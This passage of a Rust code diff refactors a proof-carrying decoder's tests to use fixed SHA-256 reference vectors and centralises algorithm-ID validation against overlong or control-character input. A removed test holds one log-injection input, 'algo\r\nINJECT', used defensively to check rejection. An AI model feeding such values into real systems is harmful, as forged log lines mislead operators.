@@ -36,6 +36,7 @@ const MAX_ALGORITHM_ID_BYTES: usize = 256;
 const MAX_OBJECT_ID_BYTES: usize = 512;
 
 #[cfg(test)]
+#[test]
 fn test_push_bounded() {
     let mut vec = vec![1, 2, 3];
     push_bounded(&mut vec, 4, 0);
@@ -76,40 +77,16 @@ fn usize_to_u64(value: usize) -> u64 {
     u64::try_from(value).unwrap_or(u64::MAX)
 }
 
-// Inline negative-path tests
 #[cfg(test)]
+#[test]
 fn test_usize_to_u64() {
-    // Test: usize::MAX should clamp to u64::MAX on 64-bit systems
-    {
-        // Test: usize::MAX should clamp to u64::MAX on 64-bit systems
-        assert_eq!(
-            usize_to_u64(usize::MAX),
-            u64::MAX,
-            "usize::MAX should clamp to u64::MAX"
-        );
-
-        // Test: zero value boundary
-        assert_eq!(usize_to_u64(0), 0, "zero should convert cleanly");
-
-        // Test: value that fits in u64 should convert exactly
-        assert_eq!(usize_to_u64(42), 42, "small values should convert exactly");
-
-        // Test: overflow behavior depends on platform
-        #[cfg(target_pointer_width = "32")]
-        {
-            // On 32-bit systems, usize::MAX fits in u64
-            assert!(usize_to_u64(usize::MAX) < u64::MAX);
-        }
-
-        #[cfg(target_pointer_width = "64")]
-        {
-            // On 64-bit systems, usize::MAX equals u64::MAX
-            assert_eq!(usize_to_u64(usize::MAX), u64::MAX);
-        }
-
-        // Test: boundary at u32::MAX
-        assert_eq!(usize_to_u64(u32::MAX as usize), u32::MAX as u64);
-    }
+    assert_eq!(usize_to_u64(0), 0);
+    assert_eq!(usize_to_u64(42), 42);
+    assert_eq!(usize_to_u64(u32::MAX as usize), u64::from(u32::MAX));
+    #[cfg(target_pointer_width = "32")]
+    assert_eq!(usize_to_u64(usize::MAX), u64::from(u32::MAX));
+    #[cfg(target_pointer_width = "64")]
+    assert_eq!(usize_to_u64(usize::MAX), u64::MAX);
 }
 
 fn update_len_prefixed(hasher: &mut Sha256, bytes: &[u8]) {
@@ -136,260 +113,49 @@ fn update_u64_field(hasher: &mut Sha256, field_domain: &'static [u8], value: u64
     hasher.update(value.to_le_bytes());
 }
 
-// Inline negative-path tests
 #[cfg(test)]
+#[test]
 fn test_update_u64_field() {
-    // Test: zero value with empty domain
-    let mut hasher = Sha256::new();
-    update_u64_field(&mut hasher, b"", 0);
-    let hash = hasher.finalize();
-    assert_eq!(
-        hash.len(),
-        32,
-        "zero value with empty domain should be valid"
-    );
-
-    // Test: maximum u64 value
-    let mut hasher = Sha256::new();
-    update_u64_field(&mut hasher, b"max_test", u64::MAX);
-    let hash = hasher.finalize();
-    assert_eq!(hash.len(), 32, "max u64 value should be handled");
-
-    // Test: same value different domains should produce different hashes
-    let mut hasher1 = Sha256::new();
-    let mut hasher2 = Sha256::new();
-    update_u64_field(&mut hasher1, b"domain_a", 12345);
-    update_u64_field(&mut hasher2, b"domain_b", 12345);
-    assert_ne!(
-        hasher1.finalize(),
-        hasher2.finalize(),
-        "different domains should produce different hashes"
-    );
-
-    // Test: same domain different values should produce different hashes
-    let mut hasher1 = Sha256::new();
-    let mut hasher2 = Sha256::new();
-    update_u64_field(&mut hasher1, b"same_domain", 1000);
-    update_u64_field(&mut hasher2, b"same_domain", 1001);
-    assert_ne!(
-        hasher1.finalize(),
-        hasher2.finalize(),
-        "different values should produce different hashes"
-    );
-
-    // Test: power-of-two values
-    let powers = [1, 2, 4, 8, 16, 32, 64, 128, 256, 512, 1024, 2048];
-    let mut power_hashes = Vec::new();
-    for &power in &powers {
-        let mut hasher = Sha256::new();
-        update_u64_field(&mut hasher, b"power", power);
-        power_hashes.push(hasher.finalize());
-    }
-    // All should be unique
-    for i in 0..power_hashes.len() {
-        for j in (i + 1)..power_hashes.len() {
-            assert_ne!(
-                power_hashes[i], power_hashes[j],
-                "power-of-two values should be unique"
-            );
-        }
-    }
-
-    // Test: boundary u64 values
-    let boundary_values = [
-        0,
-        1,
-        u8::MAX as u64,
-        u16::MAX as u64,
-        u32::MAX as u64,
-        u64::MAX - 1,
-        u64::MAX,
+    // Counts and timestamps both use LE64. Their wire field names are
+    // responsible for separating the two domains in a v3 proof.
+    const VECTORS: &[(&[u8], u64, &str)] = &[
+        (
+            b"",
+            0,
+            "374708fff7719dd5979ec875d56cd2286f6d3cf7ec317a3b25632aab28ec37bb",
+        ),
+        (
+            b"field:timestamp_epoch_secs",
+            98765,
+            "f833f541013db03aea0312e323348c7596d627023a213de150d594852e124d20",
+        ),
+        (
+            b"endian",
+            0x0102_0304_0506_0708,
+            "b385d4eac68c8ad841fb75fbc33a9fb4db18cf531b273cf0b15a3cdd6bf09ea5",
+        ),
+        (
+            b"x\0y",
+            u64::MAX,
+            "7dd4468d7d5eb83cb99b564c8d1bed37a6479d480f6540a7ab175d6b4693c886",
+        ),
+        (
+            &[b'L'; 8000],
+            1 << 63,
+            "4cb1a4923a79a3559671e4632e0c362f40ae8a116edcde470a8649395ba079cc",
+        ),
     ];
-    let mut boundary_hashes = Vec::new();
-    for &value in &boundary_values {
+    for &(domain, value, expected) in VECTORS {
         let mut hasher = Sha256::new();
-        update_u64_field(&mut hasher, b"boundary", value);
-        boundary_hashes.push(hasher.finalize());
+        update_u64_field(&mut hasher, domain, value);
+        assert_eq!(hex::encode(hasher.finalize()), expected);
     }
-    // All should be unique
-    for i in 0..boundary_hashes.len() {
-        for j in (i + 1)..boundary_hashes.len() {
-            assert_ne!(
-                boundary_hashes[i], boundary_hashes[j],
-                "boundary values should be unique"
-            );
-        }
-    }
-
-    // Test: collision resistance with count field
-    let mut u64_hasher = Sha256::new();
-    let mut count_hasher = Sha256::new();
-    let value = 98765;
-    update_u64_field(&mut u64_hasher, b"field", value);
-    update_count_field(&mut count_hasher, b"field", value as usize);
-    assert_ne!(
-        u64_hasher.finalize(),
-        count_hasher.finalize(),
-        "u64 field should differ from count field"
-    );
-
-    // Test: collision resistance with regular field
-    let mut u64_hasher = Sha256::new();
-    let mut field_hasher = Sha256::new();
-    let value = 0x1234567890ABCDEFu64;
-    update_u64_field(&mut u64_hasher, b"test", value);
-    update_field(&mut field_hasher, b"test", &value.to_le_bytes());
-    assert_ne!(
-        u64_hasher.finalize(),
-        field_hasher.finalize(),
-        "u64 field should differ from regular field"
-    );
-
-    // Test: little-endian byte order consistency
-    let value = 0x0102030405060708u64;
-    let mut hasher = Sha256::new();
-    update_u64_field(&mut hasher, b"endian", value);
-    let hash = hasher.finalize();
-
-    let mut manual_hasher = Sha256::new();
-    update_len_prefixed(&mut manual_hasher, b"endian");
-    manual_hasher.update(value.to_le_bytes());
-    let manual_hash = manual_hasher.finalize();
-
+    let mut count = Sha256::new();
+    update_count_field(&mut count, b"field:fragment_count", 98765);
     assert_eq!(
-        hash, manual_hash,
-        "u64 field should use little-endian encoding"
+        hex::encode(count.finalize()),
+        "ff3f5ed241e282a2fc38eaede43e7c59d11d30a4bcd33de31e989ec13c2c2c58"
     );
-
-    // Test: domain with special characters and u64 value
-    let special_domain = b"field!@#$%^&*()";
-    let mut hasher = Sha256::new();
-    update_u64_field(&mut hasher, special_domain, 0xDEADBEEFCAFEBABE);
-    let hash = hasher.finalize();
-    assert_eq!(
-        hash.len(),
-        32,
-        "special characters in domain should be handled"
-    );
-
-    // Test: null bytes in domain with u64 value
-    let null_domain = b"field\0with\0nulls";
-    let mut hasher = Sha256::new();
-    update_u64_field(&mut hasher, null_domain, 0x123456789ABCDEF0);
-    let hash = hasher.finalize();
-    assert_eq!(hash.len(), 32, "null bytes in domain should be handled");
-
-    // Test: very long domain with u64 value
-    let long_domain: &'static [u8] = vec![b'L'; 8000].leak();
-    let mut hasher = Sha256::new();
-    update_u64_field(&mut hasher, long_domain, 0xFEDCBA9876543210);
-    let hash = hasher.finalize();
-    assert_eq!(hash.len(), 32, "very long domain should be handled");
-
-    // Test: avalanche effect for single bit changes
-    let base_value = 0x8000000000000000u64;
-    let mut base_hasher = Sha256::new();
-    update_u64_field(&mut base_hasher, b"avalanche", base_value);
-    let base_hash = base_hasher.finalize();
-
-    let flipped_value = base_value ^ 1; // Flip lowest bit
-    let mut flipped_hasher = Sha256::new();
-    update_u64_field(&mut flipped_hasher, b"avalanche", flipped_value);
-    let flipped_hash = flipped_hasher.finalize();
-
-    assert_ne!(
-        base_hash, flipped_hash,
-        "single bit flip should change hash"
-    );
-
-    let differing_bits = base_hash
-        .iter()
-        .zip(flipped_hash.iter())
-        .map(|(a, b)| (a ^ b).count_ones())
-        .sum::<u32>();
-    assert!(
-        differing_bits > 64,
-        "single bit change should affect many output bits"
-    );
-
-    // Test: sequential values should produce different hashes
-    let base_seq = 1000000u64;
-    let mut seq_hashes = Vec::new();
-    for i in 0..10 {
-        let mut hasher = Sha256::new();
-        update_u64_field(&mut hasher, b"sequence", base_seq + i);
-        seq_hashes.push(hasher.finalize());
-    }
-    for i in 0..seq_hashes.len() {
-        for j in (i + 1)..seq_hashes.len() {
-            assert_ne!(
-                seq_hashes[i], seq_hashes[j],
-                "sequential values should be unique"
-            );
-        }
-    }
-
-    // Test: timestamp-like values (common use case)
-    let timestamps = [
-        1609459200, // 2021-01-01 00:00:00 UTC
-        1640995200, // 2022-01-01 00:00:00 UTC
-        1672531200, // 2023-01-01 00:00:00 UTC
-        1704067200, // 2024-01-01 00:00:00 UTC
-    ];
-    let mut timestamp_hashes = Vec::new();
-    for &timestamp in &timestamps {
-        let mut hasher = Sha256::new();
-        update_u64_field(&mut hasher, b"timestamp", timestamp);
-        timestamp_hashes.push(hasher.finalize());
-    }
-    for i in 0..timestamp_hashes.len() {
-        for j in (i + 1)..timestamp_hashes.len() {
-            assert_ne!(
-                timestamp_hashes[i], timestamp_hashes[j],
-                "timestamp values should be unique"
-            );
-        }
-    }
-
-    // Test: multiple u64 fields should be order-dependent
-    let mut hasher1 = Sha256::new();
-    let mut hasher2 = Sha256::new();
-    update_u64_field(&mut hasher1, b"first", 100);
-    update_u64_field(&mut hasher1, b"second", 200);
-    update_u64_field(&mut hasher2, b"second", 200);
-    update_u64_field(&mut hasher2, b"first", 100);
-    assert_ne!(
-        hasher1.finalize(),
-        hasher2.finalize(),
-        "u64 field order should matter"
-    );
-
-    // Test: empty domain vs non-empty domain with same value
-    let mut empty_hasher = Sha256::new();
-    let mut non_empty_hasher = Sha256::new();
-    update_u64_field(&mut empty_hasher, b"", 99999);
-    update_u64_field(&mut non_empty_hasher, b"domain", 99999);
-    assert_ne!(
-        empty_hasher.finalize(),
-        non_empty_hasher.finalize(),
-        "empty vs non-empty domain should differ"
-    );
-
-    // Test: deterministic behavior across multiple calls
-    for _ in 0..5 {
-        let mut hasher = Sha256::new();
-        update_u64_field(&mut hasher, b"deterministic", 0x123456789ABCDEF0);
-        let current_hash = hasher.finalize();
-
-        let mut reference_hasher = Sha256::new();
-        update_u64_field(&mut reference_hasher, b"deterministic", 0x123456789ABCDEF0);
-        let reference_hash = reference_hasher.finalize();
-
-        assert_eq!(
-            current_hash, reference_hash,
-            "u64 field should be deterministic"
-        );
-    }
 }
 
 fn output_hash_hex(output_data: &[u8]) -> String {
@@ -401,6 +167,7 @@ fn output_hash_hex(output_data: &[u8]) -> String {
 
 // Inline negative-path tests
 #[cfg(test)]
+#[test]
 fn test_output_hash_hex() {
     // Test: empty output data should produce consistent hash
     let empty_hash1 = output_hash_hex(&[]);
@@ -531,242 +298,48 @@ fn signature_hex(signing_secret: &str, payload_hash: &str) -> String {
     hex::encode(hasher.finalize())
 }
 
-// Inline negative-path tests
 #[cfg(test)]
+#[test]
 fn test_signature_hex() {
-    // Test: empty secret and empty payload hash
-    let empty_sig = signature_hex("", "");
-    assert_eq!(
-        empty_sig.len(),
-        64,
-        "empty inputs should produce 64-char hex signature"
-    );
-    assert!(
-        empty_sig.chars().all(|c| c.is_ascii_hexdigit()),
-        "signature should be valid hex"
-    );
-
-    // Test: identical secret and payload should produce valid signature
-    let identical_sig = signature_hex("same", "same");
-    assert_eq!(
-        identical_sig.len(),
-        64,
-        "identical secret/payload should be valid"
-    );
-    assert_ne!(
-        identical_sig,
-        signature_hex("", ""),
-        "identical inputs should differ from empty"
-    );
-
-    // Test: swapped secret and payload should produce different signature
-    let sig1 = signature_hex("secret", "payload");
-    let sig2 = signature_hex("payload", "secret");
-    assert_ne!(
-        sig1, sig2,
-        "swapped secret/payload should produce different signatures"
-    );
-
-    // Test: single character differences should produce very different signatures
-    let base_sig = signature_hex("secret", "hash123");
-    let modified_sig = signature_hex("secret", "hash124");
-    assert_ne!(
-        base_sig, modified_sig,
-        "single char change should change signature"
-    );
-
-    // Count differing hex characters for avalanche effect
-    let differing_chars = base_sig
-        .chars()
-        .zip(modified_sig.chars())
-        .filter(|(a, b)| a != b)
-        .count();
-    assert!(
-        differing_chars > 16,
-        "single char change should affect many signature chars"
-    );
-
-    // Test: very long secret and payload hash
-    let long_secret = "x".repeat(10000);
-    let long_payload = "a".repeat(10000);
-    let long_sig = signature_hex(&long_secret, &long_payload);
-    assert_eq!(
-        long_sig.len(),
-        64,
-        "long inputs should still produce 64-char signature"
-    );
-    assert!(
-        long_sig.chars().all(|c| c.is_ascii_hexdigit()),
-        "long inputs should produce valid hex"
-    );
-
-    // Test: special characters in secret and payload
-    let special_secret = "secret!@#$%^&*()_+-={}[]|\\:;\"'<>?,./";
-    let special_payload = "hash!@#$%^&*()_+-={}[]|\\:;\"'<>?,./";
-    let special_sig = signature_hex(special_secret, special_payload);
-    assert_eq!(
-        special_sig.len(),
-        64,
-        "special characters should be handled"
-    );
-
-    // Test: Unicode in secret and payload
-    let unicode_secret = "秘密_αρχείο";
-    let unicode_payload = "散列_κατακερματισμός";
-    let unicode_sig = signature_hex(unicode_secret, unicode_payload);
-    assert_eq!(unicode_sig.len(), 64, "Unicode should be handled correctly");
-
-    // Test: null bytes in secret and payload
-    let null_secret = "secret\0with\0nulls";
-    let null_payload = "hash\0with\0nulls";
-    let null_sig = signature_hex(null_secret, null_payload);
-    assert_eq!(null_sig.len(), 64, "null bytes should be handled");
-
-    // Test: control characters in secret and payload
-    let control_secret = "secret\r\n\t\x00\x1F";
-    let control_payload = "hash\r\n\t\x00\x1F";
-    let control_sig = signature_hex(control_secret, control_payload);
-    assert_eq!(
-        control_sig.len(),
-        64,
-        "control characters should be handled"
-    );
-
-    // Test: signature should be deterministic
-    for _ in 0..5 {
-        let sig1 = signature_hex("consistent", "test");
-        let sig2 = signature_hex("consistent", "test");
-        assert_eq!(sig1, sig2, "signature should be deterministic");
-    }
-
-    // Test: common secret/payload patterns should be unique
-    let patterns = [
-        ("secret1", "hash1"),
-        ("secret2", "hash2"),
-        ("admin", "deadbeef"),
-        ("user", "abcdef01"),
-        ("key", "fedcba98"),
+    // SHA-256 reference vectors computed with Python hashlib over the v3
+    // length-delimited fields. The middle pair has identical joined bytes.
+    let vectors = [
+        (
+            "",
+            "",
+            "aa527d164231c8ef9e55f27c682ec2b938c5933c9b916bd1bd37b38930d14b57",
+        ),
+        (
+            "test_secret",
+            "test_payload",
+            "ffe4c7dd33feb07a0dcee88cd401d4d203b72a8ff96c3e45d5a52bb4ffc9cf40",
+        ),
+        (
+            "pay",
+            "load",
+            "0fc28fc9b3678f6609306caa5331c463395259123cec15b83ba808433212bf9c",
+        ),
+        (
+            "payl",
+            "oad",
+            "d6f2073d2f95a7699fdff954c53f048a47691929187ca67cd931fa3a954a0722",
+        ),
+        (
+            "ab\0c",
+            "π💡",
+            "95417e17b32ce5cbfe312c222c8c70d17f9a6ebf8e4a7005b423aef38722361b",
+        ),
     ];
-    let mut pattern_sigs = Vec::new();
-    for (secret, payload) in patterns {
-        let sig = signature_hex(secret, payload);
-        pattern_sigs.push(sig);
-    }
-    for i in 0..pattern_sigs.len() {
-        for j in (i + 1)..pattern_sigs.len() {
-            assert_ne!(
-                pattern_sigs[i], pattern_sigs[j],
-                "different patterns should produce unique signatures"
-            );
+    for (secret, payload, expected) in vectors {
+        assert_eq!(signature_hex(secret, payload), expected);
+        if !constant_time::ct_eq(secret, payload) {
+            assert_ne!(signature_hex(payload, secret), expected);
         }
     }
-
-    // Test: weak secrets should still produce valid signatures (no validation)
-    let weak_secrets = ["", "1", "password", "123456", "admin"];
-    for &weak in &weak_secrets {
-        let sig = signature_hex(weak, "payload");
-        assert_eq!(
-            sig.len(),
-            64,
-            "weak secrets should still produce valid signatures"
-        );
-    }
-
-    // Test: malformed hex payload should be handled as raw string
-    let malformed_payloads = ["not_hex", "gggg", "ZZZZ", "12345G"];
-    for &malformed in &malformed_payloads {
-        let sig = signature_hex("secret", malformed);
-        assert_eq!(
-            sig.len(),
-            64,
-            "malformed hex payloads should be handled as raw strings"
-        );
-    }
-
-    // Test: empty secret with various payloads
-    let payloads = ["a", "ab", "abc", "1234567890abcdef"];
-    let mut empty_secret_sigs = Vec::new();
-    for &payload in &payloads {
-        let sig = signature_hex("", payload);
-        empty_secret_sigs.push(sig);
-    }
-    for i in 0..empty_secret_sigs.len() {
-        for j in (i + 1)..empty_secret_sigs.len() {
-            assert_ne!(
-                empty_secret_sigs[i], empty_secret_sigs[j],
-                "empty secret with different payloads should be unique"
-            );
-        }
-    }
-
-    // Test: various secrets with empty payload
-    let secrets = ["a", "ab", "abc", "secret123"];
-    let mut empty_payload_sigs = Vec::new();
-    for &secret in &secrets {
-        let sig = signature_hex(secret, "");
-        empty_payload_sigs.push(sig);
-    }
-    for i in 0..empty_payload_sigs.len() {
-        for j in (i + 1)..empty_payload_sigs.len() {
-            assert_ne!(
-                empty_payload_sigs[i], empty_payload_sigs[j],
-                "different secrets with empty payload should be unique"
-            );
-        }
-    }
-
-    // Test: collision resistance across domain boundaries
-    let sig1 = signature_hex("secre", "tpayload");
-    let sig2 = signature_hex("secret", "payload");
-    assert_ne!(sig1, sig2, "should prevent field boundary confusion");
-
-    // Test: case sensitivity
-    let lower_sig = signature_hex("secret", "deadbeef");
-    let upper_sig = signature_hex("SECRET", "DEADBEEF");
-    let mixed_sig = signature_hex("Secret", "DeadBeef");
-    assert_ne!(lower_sig, upper_sig, "case should matter");
-    assert_ne!(lower_sig, mixed_sig, "case should matter");
-    assert_ne!(upper_sig, mixed_sig, "case should matter");
-
-    // Test: signature should include domain separator
-    let manual_sig = {
-        let mut hasher = Sha256::new();
-        hasher.update(b"proof_carrying_signature_v3:");
-        update_field(&mut hasher, b"field:signing_secret", b"test_secret");
-        update_field(&mut hasher, b"field:payload_hash", b"test_payload");
-        hex::encode(hasher.finalize())
-    };
-    let function_sig = signature_hex("test_secret", "test_payload");
     assert_eq!(
-        manual_sig, function_sig,
-        "signature function should match manual implementation"
+        signature_hex(&"S".repeat(1_000_000), &"P".repeat(1_000_000)),
+        "870f3c679e00e6d8ce131abcf19319b74237c59861cd90fcf017fea2b92daf36"
     );
-
-    // Test: version separation (signatures should include version in domain)
-    let v3_sig = signature_hex("secret", "payload");
-    // If we had a v2 version, it should be different
-    let manual_v2_sig = {
-        let mut hasher = Sha256::new();
-        hasher.update(b"proof_carrying_signature_v2:");
-        update_field(&mut hasher, b"field:signing_secret", b"secret");
-        update_field(&mut hasher, b"field:payload_hash", b"payload");
-        hex::encode(hasher.finalize())
-    };
-    assert_ne!(
-        v3_sig, manual_v2_sig,
-        "different versions should produce different signatures"
-    );
-
-    // Test: all zeros vs all ones in hex payload
-    let zeros_sig = signature_hex("key", &"0".repeat(64));
-    let ones_sig = signature_hex("key", &"f".repeat(64));
-    assert_ne!(zeros_sig, ones_sig, "all zeros vs all ones should differ");
-
-    // Test: signature with maximum length strings
-    let max_secret = "S".repeat(1_000_000);
-    let max_payload = "P".repeat(1_000_000);
-    let max_sig = signature_hex(&max_secret, &max_payload);
-    assert_eq!(max_sig.len(), 64, "maximum length inputs should work");
 }
 
 // ---------------------------------------------------------------------------
@@ -793,10 +366,25 @@ impl AlgorithmId {
     pub fn as_str(&self) -> &str {
         &self.0
     }
+
+    // Both registration and lookup accept caller-supplied IDs. Reject invalid
+    // text before using it in diagnostics, even if it was never registered.
+    fn validation_error(&self) -> Option<String> {
+        if self.0.len() > MAX_ALGORITHM_ID_BYTES {
+            Some(format!(
+                "algorithm_id exceeds maximum length of {MAX_ALGORITHM_ID_BYTES} bytes"
+            ))
+        } else if self.0.chars().any(char::is_control) {
+            Some("algorithm_id must not contain control characters".to_string())
+        } else {
+            None
+        }
+    }
 }
 
 // Inline negative-path tests
 #[cfg(test)]
+#[test]
 fn test_algorithm_id_new() {
     // Test: empty algorithm ID should be allowed
     let empty_algo = AlgorithmId::new("");
@@ -895,6 +483,7 @@ impl Fragment {
 
 // Inline negative-path tests
 #[cfg(test)]
+#[test]
 fn test_fragment_hash() {
     // Test: empty fragment ID should be handled consistently
     let empty_id_fragment = Fragment {
@@ -1000,6 +589,8 @@ pub struct Attestation {
 /// INV-REPAIR-PROOF-BINDING: binds input_fragment_hashes to output_hash.
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 pub struct RepairProof {
+    /// Relabelable display ID derived from the initial output. The signed
+    /// identity is the object ID and the full hashes in the attestation.
     pub proof_id: String,
     pub object_id: String,
     pub input_fragment_hashes: Vec<String>,
@@ -1105,7 +696,7 @@ impl std::fmt::Display for ProofCarryingDecodeError {
 impl std::error::Error for ProofCarryingDecodeError {}
 
 /// Decode result containing reconstructed data and proof.
-#[derive(Debug, Clone, Serialize, Deserialize)]
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
 pub struct DecodeResult {
     pub object_id: String,
     pub output_data: Vec<u8>,
@@ -1159,104 +750,6 @@ impl ProofCarryingDecoder {
         }
     }
 
-    // Inline negative-path tests
-    #[cfg(test)]
-    #[allow(dead_code)]
-    fn with_audit_log_capacity_negative_path_regressions() {
-        // Test: zero capacity should clamp to 1
-        let decoder = Self::with_audit_log_capacity(ProofMode::Mandatory, "test", "secret", 0);
-        assert_eq!(
-            decoder.audit_log_capacity(),
-            1,
-            "zero capacity should clamp to 1"
-        );
-
-        // Test: very large capacity should be accepted
-        let large_cap = usize::MAX;
-        let decoder =
-            Self::with_audit_log_capacity(ProofMode::Advisory, "test", "secret", large_cap);
-        assert_eq!(
-            decoder.audit_log_capacity(),
-            large_cap,
-            "large capacity should be preserved"
-        );
-
-        // Test: empty signer ID should be allowed
-        let decoder = Self::with_audit_log_capacity(ProofMode::Mandatory, "", "secret", 100);
-        assert_eq!(decoder.signer_id, "", "empty signer ID should be preserved");
-
-        // Test: empty signing secret should be allowed
-        let decoder = Self::with_audit_log_capacity(ProofMode::Advisory, "test", "", 100);
-        assert_eq!(
-            decoder.signing_secret, "",
-            "empty signing secret should be preserved"
-        );
-
-        // Test: very long signer ID should be handled
-        let long_signer = "x".repeat(10000);
-        let decoder =
-            Self::with_audit_log_capacity(ProofMode::Mandatory, &long_signer, "secret", 100);
-        assert_eq!(
-            decoder.signer_id.len(),
-            10000,
-            "long signer ID should be preserved"
-        );
-
-        // Test: Unicode in signer ID should be supported
-        let unicode_signer = "签名者_υπογράφων";
-        let decoder =
-            Self::with_audit_log_capacity(ProofMode::Advisory, unicode_signer, "secret", 100);
-        assert_eq!(
-            decoder.signer_id, unicode_signer,
-            "Unicode signer ID should be preserved"
-        );
-
-        // Test: special characters in signing secret
-        let special_secret = "secret!@#$%^&*()";
-        let decoder =
-            Self::with_audit_log_capacity(ProofMode::Mandatory, "test", special_secret, 100);
-        assert_eq!(
-            decoder.signing_secret, special_secret,
-            "special characters in secret should be preserved"
-        );
-
-        // Test: default algorithms should always be registered
-        let decoder = Self::with_audit_log_capacity(ProofMode::Advisory, "test", "secret", 50);
-        assert_eq!(
-            decoder.registered_algorithms().len(),
-            3,
-            "should have 3 default algorithms"
-        );
-        assert!(
-            decoder
-                .registered_algorithms()
-                .iter()
-                .any(|alg| alg.as_str() == "reed_solomon_8_4"),
-            "should include reed_solomon_8_4"
-        );
-        assert!(
-            decoder
-                .registered_algorithms()
-                .iter()
-                .any(|alg| alg.as_str() == "xor_parity_2"),
-            "should include xor_parity_2"
-        );
-        assert!(
-            decoder
-                .registered_algorithms()
-                .iter()
-                .any(|alg| alg.as_str() == "simple_concat"),
-            "should include simple_concat"
-        );
-
-        // Test: audit log should start empty
-        let decoder = Self::with_audit_log_capacity(ProofMode::Mandatory, "test", "secret", 1000);
-        assert!(
-            decoder.audit_log().is_empty(),
-            "audit log should start empty"
-        );
-    }
-
     pub fn mode(&self) -> ProofMode {
         self.mode
     }
@@ -1273,21 +766,10 @@ impl ProofCarryingDecoder {
         &mut self,
         algorithm_id: AlgorithmId,
     ) -> Result<(), ProofCarryingDecodeError> {
-        // Validate algorithm_id to prevent DoS (length) and log injection (control chars).
-        // The ID appears in error messages via format!() so must be sanitized.
-        if algorithm_id.as_str().len() > MAX_ALGORITHM_ID_BYTES {
+        if let Some(reason) = algorithm_id.validation_error() {
             return Err(ProofCarryingDecodeError::ReconstructionFailed {
                 object_id: "algorithm_registration".to_string(),
-                reason: format!(
-                    "algorithm_id exceeds maximum length of {} bytes",
-                    MAX_ALGORITHM_ID_BYTES
-                ),
-            });
-        }
-        if algorithm_id.as_str().chars().any(char::is_control) {
-            return Err(ProofCarryingDecodeError::ReconstructionFailed {
-                object_id: "algorithm_registration".to_string(),
-                reason: "algorithm_id must not contain control characters".to_string(),
+                reason,
             });
         }
         if !self.registered_algorithms.contains(&algorithm_id) {
@@ -1300,118 +782,6 @@ impl ProofCarryingDecoder {
             self.registered_algorithms.push(algorithm_id);
         }
         Ok(())
-    }
-
-    // Inline negative-path test helper, invoked by the test module below.
-    #[cfg(test)]
-    fn register_algorithm_negative_path_regressions() {
-        // Test: registering duplicate algorithm should be idempotent
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        let initial_count = decoder.registered_algorithms().len();
-        decoder
-            .register_algorithm(AlgorithmId::new("reed_solomon_8_4"))
-            .unwrap(); // Already exists
-        assert_eq!(
-            decoder.registered_algorithms().len(),
-            initial_count,
-            "duplicate registration should be ignored"
-        );
-
-        // Test: registering empty algorithm ID should be allowed
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        let initial_count = decoder.registered_algorithms().len();
-        decoder.register_algorithm(AlgorithmId::new("")).unwrap();
-        assert_eq!(
-            decoder.registered_algorithms().len(),
-            initial_count + 1,
-            "empty algorithm ID should be registerable"
-        );
-
-        // Test: registering many algorithms should respect capacity
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        let initial_count = decoder.registered_algorithms().len();
-        // Try to register up to the capacity
-        for i in 0..(MAX_REGISTERED_ALGORITHMS - initial_count) {
-            decoder
-                .register_algorithm(AlgorithmId::new(format!("algo_{}", i)))
-                .unwrap();
-        }
-        // Next one should fail
-        let err = decoder
-            .register_algorithm(AlgorithmId::new("algo_overflow"))
-            .unwrap_err();
-        assert!(
-            matches!(err, ProofCarryingDecodeError::CapacityExceeded { .. }),
-            "should return CapacityExceeded when full"
-        );
-        assert!(
-            decoder.registered_algorithms().len() <= MAX_REGISTERED_ALGORITHMS,
-            "should respect maximum capacity"
-        );
-
-        // Test: case sensitivity in algorithm registration
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        decoder
-            .register_algorithm(AlgorithmId::new("CaseSensitive"))
-            .unwrap();
-        decoder
-            .register_algorithm(AlgorithmId::new("casesensitive"))
-            .unwrap();
-        let case_sensitive_count = decoder
-            .registered_algorithms()
-            .iter()
-            .filter(|alg| alg.as_str().to_lowercase() == "casesensitive")
-            .count();
-        assert_eq!(
-            case_sensitive_count, 2,
-            "case sensitivity should be preserved"
-        );
-
-        // Test: Unicode algorithm IDs should be supported
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        let initial_count = decoder.registered_algorithms().len();
-        decoder
-            .register_algorithm(AlgorithmId::new("算法_αλγόριθμος"))
-            .unwrap();
-        assert_eq!(
-            decoder.registered_algorithms().len(),
-            initial_count + 1,
-            "Unicode algorithm IDs should work"
-        );
-
-        // Test: very long algorithm ID should be rejected
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        let long_id = "x".repeat(MAX_ALGORITHM_ID_BYTES + 1);
-        let err = decoder
-            .register_algorithm(AlgorithmId::new(&long_id))
-            .unwrap_err();
-        assert!(
-            matches!(err, ProofCarryingDecodeError::ReconstructionFailed { .. }),
-            "oversized algorithm ID should be rejected"
-        );
-
-        // Test: algorithm ID at max length should be accepted
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        let initial_count = decoder.registered_algorithms().len();
-        let at_limit_id = "y".repeat(MAX_ALGORITHM_ID_BYTES);
-        decoder
-            .register_algorithm(AlgorithmId::new(&at_limit_id))
-            .unwrap();
-        assert_eq!(
-            decoder.registered_algorithms().len(),
-            initial_count + 1,
-            "algorithm ID at max length should work"
-        );
-
-        // Test: algorithm ID with control characters should be rejected
-        let mut decoder = ProofCarryingDecoder::new(ProofMode::Mandatory, "test", "secret");
-        let err = decoder
-            .register_algorithm(AlgorithmId::new("algo\r\nINJECT"))
-            .unwrap_err();
-        assert!(
-            matches!(err, ProofCarryingDecodeError::ReconstructionFailed { .. }),
-            "algorithm ID with control chars should be rejected"
-        );
     }
 
     pub fn audit_log(&self) -> &[ProofAuditEvent] {
@@ -1455,9 +825,12 @@ impl ProofCarryingDecoder {
         }
 
         if !self.registered_algorithms.contains(algorithm_id) {
+            // A registry hit has already passed validation at registration.
+            let invalid = algorithm_id.validation_error();
+            let detail = invalid.as_deref().unwrap_or(algorithm_id.as_str());
             return Err(ProofCarryingDecodeError::ReconstructionFailed {
                 object_id: object_id.to_string(),
-                reason: format!("unregistered algorithm: {algorithm_id}"),
